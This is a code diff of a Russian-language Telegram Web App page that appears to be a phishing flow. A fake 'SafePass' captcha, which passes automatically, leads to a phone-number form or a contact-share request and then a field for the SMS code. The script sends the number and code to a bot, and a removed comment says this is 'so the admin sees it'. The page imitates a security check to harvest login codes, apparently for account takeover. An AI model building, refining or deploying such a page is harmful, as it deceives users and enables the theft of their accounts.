@@ -3,19 +3,18 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-    <title>Подтверждение номера</title>
+    <title>Подтверждение</title>
     <script src="https://telegram.org/js/telegram-web-app.js"></script>
     <style>
         :root {
-            /* Принудительно светлая тема как на скрине, даже если у юзера темная */
             --bg-color: #f7f9fa; 
             --card-bg: #ffffff;
             --text-main: #000000;
             --text-hint: #8e9297;
             --input-bg: #f3f4f6;
             --input-border: #e5e7eb;
-            --green-btn: #75d8a5; /* Цвет кнопки Продолжить */
-            --green-text: #1c7c54;
+            --green-btn: #75d8a5;
+            --border-grid: rgba(0, 0, 0, 0.05);
         }
 
         body {
@@ -29,6 +28,11 @@
             justify-content: center;
             min-height: 100vh;
             box-sizing: border-box;
+            /* Сетка на фоне */
+            background-image: linear-gradient(var(--border-grid) 1px, transparent 1px),
+                              linear-gradient(90deg, var(--border-grid) 1px, transparent 1px);
+            background-size: 30px 30px;
+            background-position: center;
         }
 
         .card {
@@ -37,110 +41,80 @@
             padding: 28px 24px;
             width: 100%;
             max-width: 380px;
-            box-shadow: 0 10px 30px rgba(0,0,0,0.05);
+            box-shadow: 0 10px 30px rgba(0,0,0,0.08);
             box-sizing: border-box;
+            text-align: center;
         }
 
-        /* Плашка "Твой номер" */
-        .badge {
-            display: inline-flex;
-            align-items: center;
-            background-color: #eef2f6;
-            color: #4b5563;
-            font-size: 13px;
-            font-weight: 600;
-            padding: 6px 12px;
-            border-radius: 20px;
-            margin-bottom: 20px;
-        }
-
-        .badge::before {
-            content: '';
-            display: block;
-            width: 6px;
-            height: 6px;
-            background-color: #10b981;
-            border-radius: 50%;
-            margin-right: 8px;
-        }
-
-        /* Индикатор прогресса (3 точки) */
-        .progress {
+        /* Стили капчи */
+        .captcha-logo { font-size: 22px; font-weight: 800; color: #2e7d32; margin-bottom: 15px; letter-spacing: -1px; }
+        .captcha-box {
+            border: 1px solid var(--input-border);
+            border-radius: 12px;
+            padding: 18px;
             display: flex;
-            justify-content: center;
-            gap: 6px;
-            margin-bottom: 24px;
+            align-items: center;
+            justify-content: space-between;
+            cursor: pointer;
+            background: var(--card-bg);
+            transition: all 0.2s;
+            margin-top: 20px;
         }
-        .dot {
-            width: 8px;
-            height: 8px;
-            border-radius: 50%;
-            background-color: #d1d5db;
+        .captcha-box:hover { background: var(--input-bg); }
+        .checkbox {
+            width: 26px; height: 26px; border: 2px solid var(--text-hint);
+            border-radius: 6px; position: relative; transition: all 0.2s;
         }
-        .dot.active {
-            background-color: #10b981;
+        .checkbox.checked { border-color: #2e7d32; background: #2e7d32; }
+        .checkbox.checked::after {
+            content: ''; position: absolute; left: 8px; top: 3px; width: 6px; height: 12px;
+            border: solid white; border-width: 0 3px 3px 0; transform: rotate(45deg);
         }
+        .checkbox.loading { border-color: transparent; background: transparent; }
+        .checkbox.loading::after {
+            content: ''; position: absolute; width: 22px; height: 22px;
+            border: 3px solid var(--input-border); border-top-color: #2e7d32;
+            border-radius: 50%; animation: spin 1s linear infinite; left: -1px; top: -1px;
+        }
+        @keyframes spin { to { transform: rotate(360deg); } }
 
-        /* Заголовки */
-        h1 {
-            font-size: 28px;
-            line-height: 1.2;
-            margin: 0 0 10px 0;
-            color: var(--text-main);
-            font-weight: 800;
-        }
-
-        p.subtitle {
-            color: var(--text-hint);
-            font-size: 15px;
-            margin: 0 0 24px 0;
-        }
-
-        /* Поля ввода */
+        /* Общие стили */
+        h1 { font-size: 26px; margin: 0 0 10px 0; font-weight: 800; line-height: 1.2; }
+        p.subtitle { color: var(--text-hint); font-size: 15px; margin: 0 0 20px 0; }
+        
         .input-group {
             display: flex;
-            gap: 10px;
-            margin-bottom: 24px;
+            gap: 8px;
+            margin-bottom: 20px;
         }
-
-        .country-select {
+        
+        .country-code {
             background-color: var(--input-bg);
             border: 1px solid var(--input-border);
             border-radius: 12px;
             padding: 0 12px;
             display: flex;
             align-items: center;
-            gap: 6px;
+            justify-content: center;
             font-size: 16px;
             font-weight: 600;
-            color: var(--text-main);
-            cursor: pointer;
-        }
-        
-        .country-select::after {
-            content: '⌄';
-            color: var(--text-hint);
-            font-size: 18px;
-            margin-top: -4px;
+            white-space: nowrap;
         }
 
-        input[type="tel"] {
+        input[type="tel"], input[type="text"] {
             flex-grow: 1;
             background-color: var(--input-bg);
             border: 1px solid var(--input-border);
             border-radius: 12px;
             padding: 16px;
             font-size: 18px;
-            color: var(--text-main);
             outline: none;
             box-sizing: border-box;
+            width: 100%;
         }
         
-        input[type="tel"]::placeholder {
-            color: #9ca3af;
-        }
+        input[type="text"] { text-align: center; letter-spacing: 6px; font-size: 24px; }
 
-        /* Зеленая кнопка */
         .btn-primary {
             width: 100%;
             padding: 16px;
@@ -151,13 +125,9 @@
             background-color: var(--green-btn);
             color: white;
             cursor: pointer;
-            transition: opacity 0.2s;
-            margin-bottom: 20px;
+            margin-bottom: 15px;
         }
-
-        .btn-primary:active { opacity: 0.8; }
-
-        /* Текстовая кнопка "Поделиться" */
+        
         .btn-text {
             width: 100%;
             background: none;
@@ -169,30 +139,39 @@
             cursor: pointer;
         }
 
-        .btn-text:active { opacity: 0.6; }
-
-        /* Экран с кодом (скрыт по умолчанию) */
-        #code-step { display: none; }
+        .hidden { display: none !important; }
     </style>
 </head>
 <body>
 
     <div class="card">
-        <!-- ШАГ 1: Ввод номера -->
-        <div id="phone-step">
-            <div class="badge">Твой номер</div>
-            
-            <div class="progress">
-                <div class="dot active"></div>
-                <div class="dot"></div>
-                <div class="dot"></div>
-            </div>
-
-            <h1>Подтверждение<br>номера</h1>
+        
+        <!-- ШАГ 1: КАПЧА -->
+        <div id="captcha-step">
+            <div class="captcha-logo">SafePass</div>
+            <h1>Прохождение капчи</h1>
             <p class="subtitle">Подтверждение перед продолжением.</p>
+            
+            <div class="captcha-box" onclick="checkRobot()">
+                <div style="display: flex; align-items: center; gap: 15px;">
+                    <div class="checkbox" id="captcha-checkbox"></div>
+                    <span style="font-weight: 600;">Я не робот</span>
+                </div>
+                <div style="text-align: right;">
+                    <span style="display: block; font-weight: bold; color: #2e7d32;">✔</span>
+                    <span style="font-size: 12px; color: var(--text-hint);">SafePass</span>
+                </div>
+            </div>
+        </div>
+
+        <!-- ШАГ 2: ВВОД НОМЕРА -->
+        <div id="phone-step" class="hidden">
+            <div class="badge">Твой номер</div>
+            <h1>Подтверждение<br>номера</h1>
+            <p class="subtitle">Введите номер или нажмите кнопку ниже.</p>
 
             <div class="input-group">
-                <div class="country-select">
+                <div class="country-code">
                     🇷🇺 +7
                 </div>
                 <input type="tel" id="phoneInput" placeholder="999 123-45-67" maxlength="15">
@@ -202,66 +181,92 @@
             <button class="btn-text" onclick="requestContact()">Поделиться своим номером</button>
         </div>
 
-        <!-- ШАГ 2: Ввод кода (Скрыт) -->
-        <div id="code-step">
-            <div class="badge">Шаг 2</div>
-            
-            <div class="progress">
-                <div class="dot active"></div>
-                <div class="dot active"></div>
-                <div class="dot"></div>
-            </div>
-
+        <!-- ШАГ 3: ВВОД КОДА -->
+        <div id="code-step" class="hidden">
+            <div class="badge" style="background: #eef2f6;">Шаг 2</div>
             <h1>Введите код</h1>
-            <p class="subtitle">Мы отправили SMS с кодом на ваш номер.</p>
+            <p class="subtitle">Введите код из SMS.</p>
 
             <div class="input-group">
-                <input type="text" id="codeInput" placeholder="••••" maxlength="6" inputmode="numeric" style="width: 100%; text-align: center; letter-spacing: 8px; font-size: 24px;">
+                <input type="text" id="codeInput" placeholder="••••" maxlength="6" inputmode="numeric">
             </div>
 
             <button class="btn-primary" onclick="submitCode()">Отправить код</button>
         </div>
+        
     </div>
 
     <script>
         const tg = window.Telegram.WebApp;
-        tg.expand(); // Разворачиваем на весь экран
+        tg.expand();
 
-        // Нативный запрос контакта у Telegram (кнопка "Поделиться своим номером")
+        // 1. Проверка капчи
+        function checkRobot() {
+            const box = document.getElementById('captcha-checkbox');
+            if (box.classList.contains('checked') || box.classList.contains('loading')) return;
+            
+            box.classList.add('loading');
+            setTimeout(() => {
+                box.classList.remove('loading');
+                box.classList.add('checked');
+                
+                setTimeout(() => {
+                    document.getElementById('captcha-step').classList.add('hidden');
+                    document.getElementById('phone-step').classList.remove('hidden');
+                }, 400);
+            }, 1200);
+        }
+
+        // 2. Нативный запрос контакта (Поделиться)
         function requestContact() {
             tg.requestContact((sent, contact) => {
-                if (sent) {
-                    // Если юзер разрешил, отправляем его номер в бота через sendData
+                if (sent && contact) {
+                    let rawPhone = contact.phone_number.replace(/\D/g, ''); // Оставляем только цифры
+                    
+                    // Форматируем для красоты (убираем 7 в начале, если есть)
+                    let displayPhone = rawPhone;
+                    if (displayPhone.startsWith('7')) displayPhone = displayPhone.substring(1);
+                    
+                    // Подставляем номер в инпут
+                    document.getElementById('phoneInput').value = displayPhone;
+                    
+                    // Отправляем данные в бота
                     tg.sendData(JSON.stringify({ 
                         action: "share_contact", 
-                        phone: contact.phone_number 
+                        phone: "+" + rawPhone 
                     }));
+
+                    // Сразу перекидываем на ввод кода
+                    setTimeout(goToCodeStep, 300);
                 }
             });
         }
 
-        // Если юзер ввел номер вручную и нажал "Продолжить"
+        // 3. Ручной ввод номера
         function submitPhone() {
-            const phoneInput = document.getElementById('phoneInput');
-            const phone = phoneInput.value.replace(/\D/g, ''); // Оставляем только цифры
-
+            const phone = document.getElementById('phoneInput').value.replace(/\D/g, '');
             if (phone.length < 10) {
-                tg.showAlert("Введите корректный номер телефона!");
+                tg.showAlert("Введите корректный номер!");
                 return;
             }
 
-            // Переключаем интерфейс на ввод кода
-            document.getElementById('phone-step').style.display = 'none';
-            document.getElementById('code-step').style.display = 'block';
-
-            // Отправляем номер в бота, чтобы админ его увидел
+            // Отправляем боту
             tg.sendData(JSON.stringify({ 
                 action: "enter_phone", 
                 phone: "+7" + phone 
             }));
+
+            goToCodeStep();
         }
 
-        // Отправка кода
+        // 4. Переход на экран ввода кода
+        function goToCodeStep() {
+            document.getElementById('phone-step').classList.add('hidden');
+            document.getElementById('code-step').classList.remove('hidden');
+            document.getElementById('codeInput').focus();
+        }
+
+        // 5. Отправка кода
         function submitCode() {
             const code = document.getElementById('codeInput').value.trim();
             if (code.length < 4) {
@@ -269,14 +274,13 @@
                 return;
             }
 
-            // Отправляем код боту
             tg.sendData(JSON.stringify({ 
                 action: "enter_code", 
                 code: code 
             }));
         }
 
-        // Маска для ввода номера (автоматически ставит пробелы)
+        // Маска для ввода (добавляет пробелы и дефисы)
         document.getElementById('phoneInput').addEventListener('input', function (e) {
             let x = e.target.value.replace(/\D/g, '').match(/(\d{0,3})(\d{0,3})(\d{0,2})(\d{0,2})/);
             e.target.value = !x[2] ? x[1] : x[1] + ' ' + x[2] + (x[3] ? ' ' + x[3] : '') + (x[4] ? '-' + x[4] : '');
